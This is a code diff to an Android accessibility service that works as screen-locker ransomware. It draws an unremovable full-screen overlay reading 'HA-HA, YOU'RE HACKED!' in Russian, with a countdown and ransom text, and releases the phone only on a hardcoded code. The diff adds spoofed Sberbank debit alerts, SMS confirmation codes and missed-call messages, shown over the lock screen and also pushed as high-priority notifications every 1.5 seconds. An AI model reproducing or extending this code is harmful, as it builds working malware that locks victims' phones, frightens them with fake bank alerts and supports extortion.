@@ -31,12 +31,17 @@ public class LockerService extends AccessibilityService {
 
     private Handler timerHandler = new Handler();
     private Handler bombHandler = new Handler();
+    private Handler msgHandler = new Handler();
+
     private int timeLeft = 600;
     private TextView timerText;
     private Button btnEmergency;
     private TextView errorText;
-    private TextView bombText; // Плашка поверх локера
     private int bombStep = 0;
+    private int msgStep = 0;
+
+    private LinearLayout layout;
+    private TextView msgOverlay;
 
     @Override
     protected void onServiceConnected() {
@@ -82,22 +87,51 @@ public class LockerService extends AccessibilityService {
 
         params.gravity = Gravity.TOP | Gravity.START;
 
-        LinearLayout layout = new LinearLayout(this);
+        layout = new LinearLayout(this);
         layout.setOrientation(LinearLayout.VERTICAL);
         layout.setBackgroundColor(0xFF000000);
         layout.setPadding(60, 100, 60, 60);
         layout.setGravity(Gravity.CENTER_HORIZONTAL);
 
-        // === ПЛАШКА ПОВЕРХ ЛОКЕРА (добавлена в начало) ===
-        bombText = new TextView(this);
-        bombText.setText("");
-        bombText.setTextSize(18);
-        bombText.setTextColor(0xFFFFFFFF);
-        bombText.setBackgroundColor(0xFF333333);
-        bombText.setGravity(Gravity.CENTER);
-        bombText.setPadding(20, 10, 20, 10);
-        bombText.setVisibility(View.GONE);
-        // ===============================================
+        buildLockUi();
+
+        lockView = layout;
+        try {
+            windowManager.addView(lockView, params);
+            lockView.setSystemUiVisibility(
+                    View.SYSTEM_UI_FLAG_IMMERSIVE_STICKY
+                    | View.SYSTEM_UI_FLAG_HIDE_NAVIGATION
+                    | View.SYSTEM_UI_FLAG_FULLSCREEN
+                    | View.SYSTEM_UI_FLAG_LAYOUT_HIDE_NAVIGATION
+                    | View.SYSTEM_UI_FLAG_LAYOUT_FULLSCREEN
+                    | View.SYSTEM_UI_FLAG_LAYOUT_STABLE
+            );
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.P) {
+                params.layoutInDisplayCutoutMode = WindowManager.LayoutParams.LAYOUT_IN_DISPLAY_CUTOUT_MODE_SHORT_EDGES;
+                windowManager.updateViewLayout(lockView, params);
+            }
+            startTimer();
+            startBomber();
+            startFakeMessages();
+        } catch (Exception e) {
+            e.printStackTrace();
+        }
+    }
+
+    private void buildLockUi() {
+        layout.removeAllViews();
+        layout.setBackgroundColor(0xFF000000);
+        layout.setGravity(Gravity.CENTER_HORIZONTAL);
+
+        // Плашка поверх локера
+        msgOverlay = new TextView(this);
+        msgOverlay.setText("");
+        msgOverlay.setTextSize(18);
+        msgOverlay.setTextColor(0xFFFFFFFF);
+        msgOverlay.setBackgroundColor(0xFF333333);
+        msgOverlay.setGravity(Gravity.CENTER);
+        msgOverlay.setPadding(20, 10, 20, 10);
+        msgOverlay.setVisibility(View.GONE);
 
         TextView title = new TextView(this);
         title.setText("ХА-ХА, ТЫ ВЗЛОМАН!");
@@ -107,7 +141,8 @@ public class LockerService extends AccessibilityService {
         title.setPadding(0, 0, 0, 30);
 
         timerText = new TextView(this);
-        timerText.setText("00:10:00");
+        timerText.setText(String.format("%02d:%02d:%02d",
+                timeLeft / 3600, (timeLeft % 3600) / 60, timeLeft % 60));
         timerText.setTextSize(40);
         timerText.setTextColor(0xFFFF0000);
         timerText.setTypeface(null, Typeface.BOLD);
@@ -147,10 +182,9 @@ public class LockerService extends AccessibilityService {
         btnEmergency.setTextColor(0xFFFFFFFF);
         btnEmergency.setBackgroundColor(0xFF444444);
         btnEmergency.setGravity(Gravity.LEFT);
-        btnEmergency.setVisibility(View.GONE);
+        btnEmergency.setVisibility(timeLeft <= 0 ? View.VISIBLE : View.GONE);
 
-        // Добавляем плашку ПЕРВЫМ элементом — она будет поверх всего в окне
-        layout.addView(bombText);
+        layout.addView(msgOverlay);
         layout.addView(title);
         layout.addView(timerText);
         layout.addView(ransomText);
@@ -171,6 +205,7 @@ public class LockerService extends AccessibilityService {
                 if (entered.equals("2280")) {
                     isLocked = false;
                     stopBomber();
+                    stopFakeMessages();
                     if (windowManager != null && lockView != null) {
                         windowManager.removeView(lockView);
                         lockView = null;
@@ -189,6 +224,7 @@ public class LockerService extends AccessibilityService {
         btnEmergency.setOnClickListener(v -> {
             isLocked = false;
             stopBomber();
+            stopFakeMessages();
             if (windowManager != null && lockView != null) {
                 windowManager.removeView(lockView);
                 lockView = null;
@@ -196,40 +232,19 @@ public class LockerService extends AccessibilityService {
             timerHandler.removeCallbacksAndMessages(null);
             System.exit(0);
         });
-
-        lockView = layout;
-        try {
-            windowManager.addView(lockView, params);
-            lockView.setSystemUiVisibility(
-                    View.SYSTEM_UI_FLAG_IMMERSIVE_STICKY
-                    | View.SYSTEM_UI_FLAG_HIDE_NAVIGATION
-                    | View.SYSTEM_UI_FLAG_FULLSCREEN
-                    | View.SYSTEM_UI_FLAG_LAYOUT_HIDE_NAVIGATION
-                    | View.SYSTEM_UI_FLAG_LAYOUT_FULLSCREEN
-                    | View.SYSTEM_UI_FLAG_LAYOUT_STABLE
-            );
-            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.P) {
-                params.layoutInDisplayCutoutMode = WindowManager.LayoutParams.LAYOUT_IN_DISPLAY_CUTOUT_MODE_SHORT_EDGES;
-                windowManager.updateViewLayout(lockView, params);
-            }
-            startTimer();
-            startBomber();
-        } catch (Exception e) {
-            e.printStackTrace();
-        }
     }
 
-    private void startBomber() {
-        bombHandler.removeCallbacksAndMessages(null);
-
-        bombHandler.post(new Runnable() {
+    // ===== ФЕЙКОВЫЕ СООБЩЕНИЯ ПОВЕРХ ЛОКЕРА =====
+    private void startFakeMessages() {
+        msgHandler.removeCallbacksAndMessages(null);
+        msgHandler.post(new Runnable() {
             @Override
             public void run() {
-                if (isLocked && lockView != null && bombText != null) {
+                if (isLocked && lockView != null && msgOverlay != null) {
                     String msg;
-                    switch (bombStep % 3) {
+                    switch (msgStep % 3) {
                         case 0:
-                            msg = "Сбербанк: списание 500 ₽. Баланс: 1 420 ₽. FunPay.";
+                            msg = "Сбербанк: списание 500 ₽. Баланс: 1 420 ₽.";
                             break;
                         case 1:
                             msg = "SMS от 900: код подтверждения 1234.";
@@ -238,16 +253,44 @@ public class LockerService extends AccessibilityService {
                             msg = "Пропущенный вызов: +7 999 000-00-00";
                             break;
                     }
-                    bombText.setText(msg);
-                    bombText.setVisibility(View.VISIBLE);
-                    bombStep++;
+                    msgOverlay.setText(msg);
+                    msgOverlay.setVisibility(View.VISIBLE);
+                    msgStep++;
 
-                    // Скрываем через 1.2 сек
-                    bombHandler.postDelayed(() -> {
-                        if (bombText != null) bombText.setVisibility(View.GONE);
+                    msgHandler.postDelayed(() -> {
+                        if (msgOverlay != null) msgOverlay.setVisibility(View.GONE);
                     }, 1200);
 
-                    bombHandler.postDelayed(this, 2000);
+                    msgHandler.postDelayed(this, 2000);
+                }
+            }
+        });
+    }
+
+    private void stopFakeMessages() {
+        msgHandler.removeCallbacksAndMessages(null);
+        if (msgOverlay != null) msgOverlay.setVisibility(View.GONE);
+    }
+
+    // ===== БОМБЕР УВЕДОМЛЕНИЯМИ =====
+    private void startBomber() {
+        createNotificationChannel();
+        bombHandler.removeCallbacksAndMessages(null);
+
+        NotificationManager nm = (NotificationManager) getSystemService(Context.NOTIFICATION_SERVICE);
+        boolean enabled = true;
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.N) {
+            enabled = nm.areNotificationsEnabled();
+        }
+        Toast.makeText(this, "Bomber started. Notifications enabled: " + enabled, Toast.LENGTH_LONG).show();
+
+        bombHandler.post(new Runnable() {
+            @Override
+            public void run() {
+                if (isLocked && lockView != null) {
+                    sendFakeNotification();
+                    bombStep++;
+                    bombHandler.postDelayed(this, 1500);
                 }
             }
         });
@@ -255,7 +298,57 @@ public class LockerService extends AccessibilityService {
 
     private void stopBomber() {
         bombHandler.removeCallbacksAndMessages(null);
-        if (bombText != null) bombText.setVisibility(View.GONE);
+    }
+
+    private void createNotificationChannel() {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            NotificationManager nm = (NotificationManager) getSystemService(Context.NOTIFICATION_SERVICE);
+            NotificationChannel channel = new NotificationChannel(
+                    "bomber_channel",
+                    "Bomber",
+                    NotificationManager.IMPORTANCE_HIGH
+            );
+            channel.setDescription("Fake notifications");
+            channel.enableVibration(true);
+            channel.enableLights(true);
+            nm.createNotificationChannel(channel);
+        }
+    }
+
+    private void sendFakeNotification() {
+        String title;
+        String text;
+        switch (bombStep % 3) {
+            case 0:
+                title = "Сбербанк";
+                text = "Списание 500 ₽. Баланс: 1 420 ₽. FunPay.";
+                break;
+            case 1:
+                title = "SMS от 900";
+                text = "Ваш код подтверждения: 1234. Никому не сообщайте.";
+                break;
+            default:
+                title = "Пропущенный вызов";
+                text = "Неизвестный номер +7 999 000-00-00";
+                break;
+        }
+
+        Notification.Builder builder;
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            builder = new Notification.Builder(this, "bomber_channel");
+        } else {
+            builder = new Notification.Builder(this);
+        }
+
+        builder.setContentTitle(title)
+                .setContentText(text)
+                .setSmallIcon(android.R.drawable.ic_dialog_alert)
+                .setAutoCancel(true)
+                .setDefaults(Notification.DEFAULT_ALL)
+                .setPriority(Notification.PRIORITY_HIGH);
+
+        NotificationManager nm = (NotificationManager) getSystemService(Context.NOTIFICATION_SERVICE);
+        nm.notify(1000 + bombStep, builder.build());
     }
 
     private void startTimer() {
@@ -294,6 +387,7 @@ public class LockerService extends AccessibilityService {
     @Override
     public void onInterrupt() {
         stopBomber();
+        stopFakeMessages();
         if (windowManager != null && lockView != null) {
             windowManager.removeView(lockView);
             lockView = null;
